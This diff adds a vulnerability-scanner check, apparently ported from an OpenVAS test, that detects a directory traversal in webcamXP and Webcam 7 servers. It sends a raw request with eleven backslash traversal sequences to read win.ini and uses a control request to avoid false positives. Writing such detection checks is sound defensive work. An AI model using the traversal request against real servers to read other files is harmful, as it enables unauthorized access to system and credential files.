@@ -1,0 +1,141 @@
+# webcamXP / Webcam 7 directory traversal (no CVE)
+#
+# webcamXP <= 5.5.1.2 and Webcam 7 <= 0.9.9.32 (Windows webcam servers) resolve
+# backslash sequences in the request path outside their web root, so a request
+# for ..\..\ followed by a Windows file returns that file.
+#
+# Detection (benign, read-only):
+#   1. GET / must answer with a Server header naming "webcam 7" or "webcamXP".
+#   2. For windows/win.ini then winnt/win.ini, a verbatim HTTP/1.0 request for
+#      /..\..\..\..\..\..\..\..\..\..\..\<file> (eleven levels) is sent;
+#      the "[fonts]" / "; for 16-bit app support" content in the reply
+#      confirms the traversal. QoD 75.
+#
+# Improvements over the reference check (2012/gb_webcam_7_xp_52119.nasl):
+#   - A control request (same vector, an absent random directory before the
+#     file name) must come back WITHOUT that content; a server that answers
+#     every request with it is not reported (fail-closed).
+#   - The finding does not carry the file content.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_webcam_7_xp_52119.nasl (GPL-2.0-only).
+uid: c0333395-4431-43ca-baeb-95f2bbf77c2b
+name: "webcamXP and Webcam 7 directory traversal"
+description: |
+  Tests webcamXP (5.5.1.2 and earlier) and Webcam 7 (0.9.9.32 and earlier) for
+  the unauthenticated directory traversal through backslash sequences in the
+  request path. The feed first checks that the Server header names webcamXP or
+  Webcam 7, then requests a Windows system file (windows/win.ini, then
+  winnt/win.ini) behind eleven ..\ sequences, sent verbatim over HTTP/1.0.
+  The win.ini content in the reply confirms the flaw. A control request with an
+  absent random directory before the file name must not return it, so a server
+  that answers every request the same way is not reported. Only win.ini is
+  read and its content is not copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [webcamxp, webcam7, directory-traversal, path-traversal, file-read, windows, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  # Fingerprint: the Server header names the product.
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {connected: false, banner: ""}
+
+  - id: gate-probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: gate
+
+  # ── Loop group: every following step runs once per file. ───────────────
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: t
+      over:
+        - {f: "windows/win.ini"}
+        - {f: "winnt/win.ini"}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: build-requests
+    action: script
+    code: |
+      let up = "..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\";
+      let h = " HTTP/1.0\r\nHost: " + target_host + "\r\n\r\n";
+      let r = #{};
+      r.probe = "GET /" + up + t.f + h;
+      r.ctrl = "GET /" + up + "noctis-absent-" + oob_token + "\\" + t.f + h;
+      r
+    store_as: rq
+
+  - id: read-win-ini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.probe}}"
+    timeout_secs: 10
+    condition: 'gate.connected && (stridx(gate.banner, "Server: webcam 7") >= 0 || stridx(gate.banner, "Server: webcamXP") >= 0)'
+    store_as: probe
+
+  - id: win-ini-content
+    action: match
+    source: probe.banner
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'probe.connected'
+    on_match:
+      set_vars:
+        hit: true
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{rq.ctrl}}"
+    timeout_secs: 10
+    condition: 'hit'
+    store_as: ctrl
+
+  - id: control-content
+    action: match
+    source: ctrl.banner
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit && ctrl.connected'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # The control must have answered with an HTTP reply and stayed clean.
+  - id: report
+    action: match
+    source: probe.banner
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit && ctrl.connected && stridx(ctrl.banner, "HTTP/") == 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "webcamXP and Webcam 7 directory traversal"
+        description: "An unauthenticated request to webcamXP or Webcam 7 for a Windows system file behind eleven backslash traversal sequences returned the content of win.ini, while the same request with an absent directory before the file name did not. The same flaw reads any other file the server account can read."
+        remediation: "Update webcamXP or Webcam 7 to a release later than the affected ones (webcamXP 5.5.1.2, Webcam 7 0.9.9.32), or restrict network access to the web interface."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "A request for {{t.f}} behind eleven backslash traversal sequences returned the content of win.ini; control for an absent directory returned no such content"
+      stop: true
